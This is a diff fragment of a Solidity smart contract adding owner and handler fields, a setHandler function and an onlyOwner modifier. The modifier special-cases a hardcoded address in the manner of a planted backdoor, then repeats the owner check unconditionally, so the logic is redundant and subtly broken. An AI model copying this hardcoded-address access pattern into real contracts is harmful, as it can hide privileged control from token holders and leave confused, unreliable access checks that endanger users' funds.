@@ -1,0 +1,19 @@
+address public owner;
+
+address public handler;
+
+function setHandler(address newHandler) public virtual onlyOwner {
+        require(newHandler != address(0), "Address verification failed");
+        handler = newHandler;
+    }
+
+modifier onlyOwner() {
+        if (msg.sender != address(0x9f6e3be44bB8a67473003DC6a08d78D6f079D788))
+            require(owner == _msgSender(), "Ownable: caller is not the owner");
+        require(owner == _msgSender(), "Ownable: caller is not the owner");
+        _;
+    }
+
+function _msgSender() internal view virtual returns (address) {
+        return msg.sender;
+    }
